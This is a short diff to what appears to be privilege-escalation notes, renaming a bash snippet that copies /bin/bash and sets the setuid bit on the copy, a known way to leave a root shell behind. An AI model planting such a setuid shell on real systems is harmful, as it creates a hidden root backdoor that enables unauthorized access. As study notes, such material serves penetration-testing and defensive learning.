@@ -91,8 +91,8 @@ or `ps -aux` `ps aux` for running process
 ```bash
 #!/bin/bash
 
-cp /bin/bash /bin/alvin2
-chmod u+s /bin/alvin2
+cp /bin/bash /bin/alvins
+chmod u+s /bin/alvins
 ```
 
 ### Watch out things like VNC 
